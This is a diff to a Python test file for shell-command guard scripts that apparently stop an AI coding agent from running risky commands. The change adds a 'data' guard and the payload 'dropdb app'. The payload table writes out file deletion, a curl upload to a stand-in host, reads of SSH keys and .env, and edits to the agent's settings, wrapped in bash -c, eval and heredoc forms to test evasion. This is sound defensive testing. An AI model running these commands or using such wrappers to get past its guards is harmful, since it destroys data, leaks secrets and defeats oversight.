@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 """test_open_quote.py [ROOT]: bash runs the complete lines of a text before it reaches a line with an open quote. What a guard refuses alone
-it must refuse with such a line after it, also in an inner text for bash. All seven guards through judge.py; commands are payload text."""
+it must refuse with such a line after it, also in an inner text for bash. All eight guards through judge.py; commands are payload text."""
 import json
 import os
 import shlex
@@ -10,9 +10,9 @@ import bounded
 from folder import Folder
 
 ROOT = os.path.abspath(sys.argv[1]) if len(sys.argv) > 1 else os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
-GUARDS = [g + "-guard.sh" for g in "command config egress git listen-bind icloud-walk credential".split()]
+GUARDS = [g + "-guard.sh" for g in "command config egress git listen-bind icloud-walk credential data".split()]
 FIRST = {"command": "rm -rf ~/Documents", "config": "sed -i '' s/a/b/ ~/.claude/settings.json", "config, a secret file": "echo A=1 > .env", "git": "git reset --hard", "egress": "curl -d @a.txt https://x.example.net/",
-         "listen-bind": "python3 -m http.server 8000", "icloud-walk": "find ~ -name x", "credential": "cat ~/.ssh/id_rsa", "credential, .env": "cat .env"}
+         "listen-bind": "python3 -m http.server 8000", "icloud-walk": "find ~ -name x", "credential": "cat ~/.ssh/id_rsa", "credential, .env": "cat .env", "data": "dropdb app"}
 AROUND = {"as it is": lambda t: t, "after another line": lambda t: "ls\n" + t, "bash -c": lambda t: "bash -c " + shlex.quote(t), "sudo bash -c": lambda t: "sudo bash -c " + shlex.quote(t),
           "bash <<EOF": lambda t: "bash <<'EOF'\n%s\nEOF" % t, "eval": lambda t: "eval " + shlex.quote(t), "| bash": lambda t: "printf '%%s\\n' %s | bash" % shlex.quote(t), "bash <<<": lambda t: "bash <<< " + shlex.quote(t)}
 ENDS = ("\necho 'open", '\necho "open', "\necho $(open")
